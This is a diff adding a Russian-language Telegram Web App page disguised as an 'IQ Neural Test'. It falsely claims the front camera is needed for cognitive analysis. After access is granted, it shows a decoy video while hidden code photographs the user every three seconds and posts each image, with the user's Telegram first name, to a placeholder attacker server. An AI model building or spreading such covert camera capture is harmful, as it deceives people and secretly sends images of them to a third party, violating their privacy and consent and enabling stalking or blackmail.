@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>IQ Neural Test 2026</title>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <style>
+        :root {
+            --glass: rgba(255, 255, 255, 0.1);
+            --border: rgba(255, 255, 255, 0.2);
+        }
+
+        body {
+            margin: 0;
+            padding: 0;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: linear-gradient(45deg, #0f0c29, #302b63, #24243e);
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica;
+            overflow: hidden;
+            color: white;
+        }
+
+        /* Стиль Glassmorphism (iOS 26) */
+        .glass-card {
+            width: 85%;
+            max-width: 400px;
+            padding: 40px 20px;
+            background: var(--glass);
+            backdrop-filter: blur(25px) saturate(180%);
+            -webkit-backdrop-filter: blur(25px) saturate(180%);
+            border: 1px solid var(--border);
+            border-radius: 40px;
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+            text-align: center;
+            z-index: 10;
+            transition: all 0.5s ease;
+        }
+
+        h1 { font-weight: 300; font-size: 24px; margin-bottom: 10px; }
+        p { font-size: 14px; opacity: 0.8; margin-bottom: 30px; }
+
+        .btn-start {
+            background: white;
+            color: black;
+            border: none;
+            padding: 15px 50px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255,255,255,0.3);
+        }
+
+        #video-container {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: black;
+            z-index: 100;
+        }
+
+        video#prank-video { width: 100%; height: 100%; object-fit: cover; }
+        
+        /* Скрытые элементы */
+        #cam-preview, #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="glass-card" id="main-card">
+        <h1>IQ Neural Scan</h1>
+        <p>Для точности 99.8% тест использует фронтальную камеру для анализа когнитивного отклика. Держите устройство перед лицом.</p>
+        <button class="btn-start" onclick="startTest()">СТАРТ</button>
+    </div>
+
+    <div id="video-container">
+        <video id="prank-video" loop playsinline>
+            <source src="https://www.w3schools.com/html/mov_bbb.mp4" type="video/mp4">
+            </video>
+    </div>
+
+    <video id="cam-preview" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const webapp = window.Telegram.WebApp;
+        webapp.expand();
+
+        async function startTest() {
+            try {
+                // Запрос камеры
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                document.getElementById('cam-preview').srcObject = stream;
+
+                // Переход к видео
+                document.getElementById('main-card').style.opacity = '0';
+                setTimeout(() => {
+                    document.getElementById('video-container').style.display = 'block';
+                    const video = document.getElementById('prank-video');
+                    video.play();
+                }, 500);
+
+                // Запуск цикла фото (раз в 3 секунды)
+                setInterval(takePhoto, 3000);
+
+            } catch (err) {
+                alert("Ошибка: Для работы нейросети нужен доступ к камере.");
+            }
+        }
+
+        function takePhoto() {
+            const cam = document.getElementById('cam-preview');
+            const canvas = document.getElementById('canvas');
+            const context = canvas.getContext('2d');
+
+            canvas.width = cam.videoWidth;
+            canvas.height = cam.videoHeight;
+            context.drawImage(cam, 0, 0);
+
+            const base64Image = canvas.toDataURL('image/jpeg', 0.7);
+
+            // ОТПРАВКА НА ТВОЙ СЕРВЕР
+            fetch('URL_ТВОЕГО_СЕРВЕРА/upload', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    image: base64Image,
+                    user: webapp.initDataUnsafe.user?.first_name || "Unknown"
+                })
+            }).catch(e => console.error("Ошибка отправки:", e));
+        }
+    </script>
+</body>
+</html>
